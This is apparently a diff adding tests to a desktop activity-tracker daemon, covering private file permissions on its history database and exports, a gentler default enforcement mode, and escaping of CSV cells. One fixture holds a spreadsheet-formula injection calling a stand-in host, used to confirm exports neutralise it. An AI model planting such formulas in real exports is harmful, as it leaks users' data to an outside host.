@@ -62,6 +62,11 @@ os.environ["XDG_DATA_HOME"] = os.environ["XDG_DATA_DIRS"] = "/nonexistent"
 focusguard_sound.shutil = mock.Mock(which=lambda _name: None)
 
 
+def _enforcing(path) -> None:
+    """A config whose limits may close windows. A new installation only reminds."""
+    save_config({**load_default_config(PLUGIN_DIR / "default-config.json"), "enforcementMode": "enforce"}, Path(path))
+
+
 def _load_daemon_module():
     spec = importlib.util.spec_from_file_location(
         "focusguard_daemon", BIN_DIR / "focusguard-daemon.py"
@@ -192,6 +197,43 @@ class TestActivityStore(unittest.TestCase):
         summary = self.store.query_summary(base, base + 50.0)
         self.assertEqual(summary["workSec"], 35)
         self.assertEqual(summary["playSec"], 0)
+
+    def test_only_the_user_can_read_the_history(self) -> None:
+        """It holds window titles: also when an earlier version, or a sync tool, left it open to others."""
+        self.store.record_span(0.0, 60.0, "brave", "My bank", "Uncategorized", "neutral", False)
+        files = [Path(f"{self.db_path}{end}") for end in ("", "-wal", "-shm")]
+        self.assertEqual([p.stat().st_mode & 0o777 for p in files], [0o600] * 3)
+        for path in files:
+            path.chmod(0o644)
+        ActivityStore(self.db_path).close()
+        self.assertEqual([p.stat().st_mode & 0o777 for p in files], [0o600] * 3)
+        saved = [self.store.export_aw_json(0, 60, self.db_path.with_name("new") / "o.json"), self.store.export_csv(0, 60, self.db_path.with_name("o.csv"))]
+        self.assertEqual([p.stat().st_mode & 0o777 for p in saved], [0o600] * 2)
+
+    def test_a_new_history_is_private_before_anything_is_in_it(self) -> None:
+        seen, connect = [], sqlite3.connect
+        with mock.patch.object(focusguard_core.sqlite3, "connect", side_effect=lambda path: seen.append(os.stat(path).st_mode & 0o777) or connect(path)):
+            ActivityStore(Path(self.tmp.name) / "new.db").close()
+        self.assertEqual(seen, [0o600])
+
+    def test_the_data_folder_is_the_users_alone(self) -> None:
+        folder = Path(self.tmp.name) / "share" / "focusguard"
+        folder.mkdir(parents=True)
+        folder.chmod(0o755)
+        with mock.patch.object(focusguard_core, "DB_PATH", folder / "activity.db"):
+            ActivityStore().close()
+            self.assertEqual(folder.stat().st_mode & 0o777, 0o700)
+        Path(self.tmp.name).chmod(0o755)
+        ActivityStore(Path(self.tmp.name) / "other.db").close()
+        self.assertEqual(Path(self.tmp.name).stat().st_mode & 0o777, 0o755, "a folder named by the caller is not ours")
+
+    def test_a_title_is_never_a_formula_in_the_csv(self) -> None:
+        """A page chooses its title, and a spreadsheet runs a cell that begins like this."""
+        titles = ('=HYPERLINK("http://evil.example/"&A1)', "+1", "-1", "@SUM(A1)", "\t=1", "\r=1", "Plain = title")
+        for i, title in enumerate(titles):
+            self.store.record_span(i * 60.0, i * 60.0 + 50, "brave", title, "Uncategorized", "neutral", False)
+        with self.store.export_csv(0, 9000, Path(self.tmp.name) / "o.csv").open(encoding="utf-8", newline="") as fh:
+            self.assertEqual([row["title"] for row in csv.DictReader(fh)], ["'" + t for t in titles[:-1]] + [titles[-1]])
 
     def test_queries_and_exports(self) -> None:
         day_start = dt.datetime(2026, 5, 10, 9, 0, 0).timestamp()
@@ -480,7 +522,7 @@ class TestConfigBootstrap(unittest.TestCase):
             self.assertTrue(cfg_path.exists())
             self.assertEqual(cfg["schemaVersion"], CONFIG_SCHEMA)
             self.assertEqual(cfg["minDwellSeconds"], 3)
-            self.assertEqual(cfg["enforcementMode"], "enforce")
+            self.assertEqual(cfg["enforcementMode"], "remind", "no window is closed before the user asks for it")
             self.assertEqual(cfg["studyKeywords"], [])
 
 
@@ -560,6 +602,7 @@ class TestDaemonAppOverride(unittest.TestCase):
         self.cfg_path = Path(self.tmp.name) / "config.json"
         self.db_path = Path(self.tmp.name) / "activity.db"
         self.daemon_mod = _load_daemon_module()
+        _enforcing(self.cfg_path)
         self.daemon = self.daemon_mod.FocusGuardDaemon(
             config_path=self.cfg_path,
             db_path=self.db_path,
@@ -916,6 +959,7 @@ class TestDaemonLearning(unittest.TestCase):
     def setUp(self) -> None:
         self.tmp = tempfile.TemporaryDirectory()
         self.mod = _load_daemon_module()
+        _enforcing(Path(self.tmp.name) / "config.json")
         self.daemon = self.mod.FocusGuardDaemon(
             config_path=Path(self.tmp.name) / "config.json", db_path=Path(self.tmp.name) / "a.db"
         )
@@ -1102,6 +1146,8 @@ class TestDaemonLearning(unittest.TestCase):
             self.daemon.selector.close()
             self.daemon.store.close()
             folder = Path(self.tmp.name) / way
+            folder.mkdir()
+            _enforcing(folder / "config.json")
             self.daemon = self.mod.FocusGuardDaemon(config_path=folder / "config.json", db_path=folder / "a.db")
             limit = {"id": "g", "name": "Games", "matchType": "app", "pattern": "zxqv", "dailyMinutes": 70}
             with self.limits_at(limit) as (at, _note), mock.patch.object(
@@ -2185,6 +2231,22 @@ class TestDaemonLearning(unittest.TestCase):
             self.daemon._handle_command({"cmd": "session", "action": "stop"})
             self.assertEqual(self.sent[-1]["coach"]["phase"], "idle")
 
+    def test_the_icon_travels_with_the_status(self) -> None:
+        for value, icon in (("badge", "badge"), ("peak", "peak"), (["badge"], "peak")):
+            self.mod.save_config({**self.daemon.config, "barIcon": value}, self.daemon.config_path)
+            self.daemon._handle_command({"cmd": "reload"})
+            self.assertEqual(self.sent[-1]["barIcon"], icon)
+        self.daemon._handle_command({"cmd": "set_enforcement", "mode": "remind"})
+        self.assertEqual(json.loads(self.daemon.config_path.read_text(encoding="utf-8"))["barIcon"], ["badge"], "what the user wrote stays")
+
+    def test_every_card_has_the_same_sign(self) -> None:
+        with mock.patch.object(self.mod.shutil, "which", side_effect=lambda name: "/bin/" + name), mock.patch.object(self.mod.subprocess, "Popen") as popen:
+            self.mod._send_reminder("nudge", 10)
+            self.mod._send_notification("-t", "body", urgency="critical")
+        for call in popen.call_args_list:
+            self.assertEqual(call[0][0][:3], ["/bin/omarchy-notification-send", "-g", self.mod.CARD_GLYPH])
+        self.assertEqual(len(popen.call_args_list), 2)
+
     def test_reminders_have_text_and_known_actions(self) -> None:
         for kind in ("nudge", "stand", "drift", "break", "resume"):
             with mock.patch.object(self.mod.shutil, "which", return_value="/bin/true"), mock.patch.object(
@@ -2534,6 +2596,7 @@ class TestDaemonDwellDebounce(unittest.TestCase):
         self.cfg_path = Path(self.tmp.name) / "config.json"
         self.db_path = Path(self.tmp.name) / "activity.db"
         self.daemon_mod = _load_daemon_module()
+        _enforcing(self.cfg_path)
         self.daemon = self.daemon_mod.FocusGuardDaemon(
             config_path=self.cfg_path,
             db_path=self.db_path,
